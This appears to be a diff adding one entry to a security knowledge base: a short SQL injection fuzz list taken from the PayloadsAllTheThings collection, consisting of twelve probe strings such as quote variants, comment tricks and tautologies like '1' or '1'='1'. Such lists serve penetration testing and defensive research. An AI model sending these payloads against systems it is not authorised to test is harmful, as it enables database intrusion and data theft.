@@ -1,0 +1,22 @@
+---
+source: payloadsallthethings
+source_url: https://github.com/swisskyrepo/PayloadsAllTheThings
+source_path: SQL Injection/Intruder/Generic_Fuzz.txt
+license: MIT License
+ingested_at: 2026-09-15
+vuln_class: sql-injection
+node_type: kb
+---
+
+1
+1'
+1"
+[1]
+1`
+1\
+1/*'*/
+1/*!1111'*/
+1'||'asd'||'
+1' or '1'='1
+1 or 1=1
+'or''='
